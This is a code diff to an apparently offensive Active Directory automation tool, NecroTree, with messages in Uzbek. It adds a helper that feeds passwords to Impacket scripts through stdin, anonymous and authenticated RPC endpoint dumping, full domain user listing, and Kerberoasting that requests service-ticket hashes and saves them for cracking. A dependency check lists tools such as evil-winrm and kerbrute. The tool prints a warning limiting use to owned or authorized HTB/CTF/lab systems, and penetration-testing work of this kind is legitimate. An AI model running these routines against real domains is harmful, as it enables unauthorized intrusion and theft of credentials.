@@ -137,6 +137,38 @@ def run_interactive(label: str, argv: list[str], outdir: Path) -> int:
         return 127
 
 
+def run_secret_cli(label: str, script: str, args: list[str], password: str,
+                   outdir: Path, timeout: int = 180) -> tuple[int, str]:
+    """Run an Impacket script with the secret inserted after process creation."""
+    code = ("import runpy,sys; a=sys.argv[1:]; script=a.pop(0); "
+            "secret=sys.stdin.readline().rstrip('\\n'); "
+            "a=[x.replace('__NECROTREE_SECRET__',secret) for x in a]; "
+            "sys.argv=[script,*a]; runpy.run_path(script,run_name='__main__')")
+    argv = [sys.executable, "-c", code, script, *args]
+    print(f"\n[+] {label} (password stdin orqali, argv/logga yozilmaydi)")
+    try:
+        cp = subprocess.run(argv, input=password + "\n", text=True, stdout=subprocess.PIPE,
+            stderr=subprocess.STDOUT, timeout=timeout, check=False)
+        result = cp.stdout or ""
+        write_text(outdir / f"{safe_name(label)}.txt", result)
+        for line in result.splitlines()[:35]:
+            print("    " + line)
+        if len(result.splitlines()) > 35:
+            print("    … to‘liq natija faylda")
+        if cp.returncode:
+            print(f"    [!] exit={cp.returncode}")
+        return cp.returncode, result
+    except subprocess.TimeoutExpired as exc:
+        result = (exc.stdout.decode(errors="replace") if isinstance(exc.stdout, bytes)
+                  else exc.stdout or "") + f"\n[TIMEOUT after {timeout}s]\n"
+        write_text(outdir / f"{safe_name(label)}.txt", result)
+        return 124, result
+    except FileNotFoundError:
+        result = f"[SKIP] script topilmadi: {script}\n"
+        write_text(outdir / f"{safe_name(label)}.txt", result)
+        return 127, result
+
+
 def confirm_scope(target: str) -> None:
     print(f"Nishon: {target}")
     print("Faqat o‘zingizga tegishli yoki yozma ruxsat berilgan HTB/CTF/lab tizimida davom eting.")
@@ -251,6 +283,9 @@ def anonymous_enum(target: str, outdir: Path, domain: str | None) -> list[str]:
     run_capture("smb-anonymous-shares", ["smbclient", "-N", "-L", f"//{target}"], outdir, 60)
     run_capture("smbmap-anonymous", ["smbmap", "-H", target, "-u", "", "-p", "",
                 "--no-color", "--no-update", "-q"], outdir, 90)
+    rpcdump = shutil.which("rpcdump.py") or shutil.which("impacket-rpcdump")
+    if rpcdump:
+        run_capture("rpc-anonymous-endpoints", [rpcdump, target], outdir, 120)
     _, rpc = run_capture("rpc-anonymous", ["rpcclient", "-U", "", "-N", target, "-c",
         "querydominfo;getdompwinfo;enumdomusers;enumdomgroups"], outdir, 90)
     users.update(re.findall(r"(?im)\buser:\[([^\]]+)\]", rpc))
@@ -278,6 +313,16 @@ def credential_enum(target: str, domain: str, username: str, password: str,
         run_capture("smb-auth-shares", ["smbclient", "-A", str(auth), "-L", f"//{target}"], outdir, 90)
         run_capture("rpc-auth-domain-enum", ["rpcclient", "-A", str(auth), target, "-c",
             "querydominfo;getdompwinfo;enumdomusers;enumdomgroups"], outdir, 120)
+
+    rpcdump = shutil.which("rpcdump.py") or shutil.which("impacket-rpcdump")
+    if rpcdump:
+        run_secret_cli("rpc-auth-endpoints", rpcdump,
+            [f"{domain}/{username}:__NECROTREE_SECRET__@{target}"], password, outdir)
+    getadusers = shutil.which("GetADUsers.py") or shutil.which("impacket-GetADUsers")
+    if getadusers:
+        run_secret_cli("impacket-auth-users", getadusers,
+            ["-all", "-dc-ip", target,
+             f"{domain}/{username}:__NECROTREE_SECRET__@{target}"], password, outdir)
 
     run_capture("smbmap-auth-recursive", ["smbmap", "-H", target, "-u", username, "-d", domain,
         "--prompt", "--no-color", "--no-update", "-r"], outdir, 300)
@@ -361,12 +406,12 @@ def adcs_audit(target: str, domain: str, username: str, password: str,
         print(f"[!] Certipy xatosi: {exc}")
 
 
-def kerberoast_audit(target: str, domain: str, username: str, outdir: Path) -> None:
-    # Impacket prompts on the controlling terminal; no password is placed in argv.
+def kerberoast_audit(target: str, domain: str, username: str, password: str, outdir: Path) -> None:
     prefix = outdir / "kerberoast"
-    target_arg = f"{domain}/{username}@{target}"
-    run_interactive("Kerberoast SPN audit (parol terminalda so‘raladi)",
-        [GETSPN, target_arg, "-dc-ip", target, "-request", "-outputfile", str(prefix) + ".hashes"], outdir)
+    target_arg = f"{domain}/{username}:__NECROTREE_SECRET__@{target}"
+    if Path(GETSPN).exists() or shutil.which(GETSPN):
+        run_secret_cli("Kerberoast SPN audit", GETSPN,
+            [target_arg, "-dc-ip", target, "-request", "-outputfile", str(prefix) + ".hashes"], password, outdir, 600)
     if Path(str(prefix) + ".hashes").exists():
         Path(str(prefix) + ".hashes").chmod(0o600)
 
@@ -486,7 +531,8 @@ def ensure_local_bloodhound(base_url: str) -> bool:
 
 def command_doctor(_: argparse.Namespace) -> int:
     commands = ["nmap", "ldapsearch", "smbclient", "rpcclient", "enum4linux-ng", "smbmap",
-                "bloodhound-python", "GetNPUsers.py", "GetUserSPNs.py", "evil-winrm", "certipy", "kerbrute"]
+                "rpcdump.py", "GetADUsers.py", "bloodhound-python", "GetNPUsers.py",
+                "GetUserSPNs.py", "evil-winrm", "certipy", "kerbrute"]
     print("NecroTree dependency check (optional tools may be absent):")
     for command in commands:
         path = shutil.which(command)
@@ -511,7 +557,7 @@ def command_run(ns: argparse.Namespace) -> int:
         users = kerberos_user_enum(target, ns.domain, users, outdir)
         if ns.roast:
             asrep_audit(target, ns.domain, users, outdir)
-            kerberoast_audit(target, ns.domain, ns.username, outdir)
+            kerberoast_audit(target, ns.domain, ns.username, password, outdir)
         adcs_audit(target, ns.domain, ns.username, password, found_ports, ns.dc_host, outdir)
         if ns.bloodhound:
             archive = bloodhound_collect(target, ns.domain, ns.username, password, ns.dc_host, outdir)
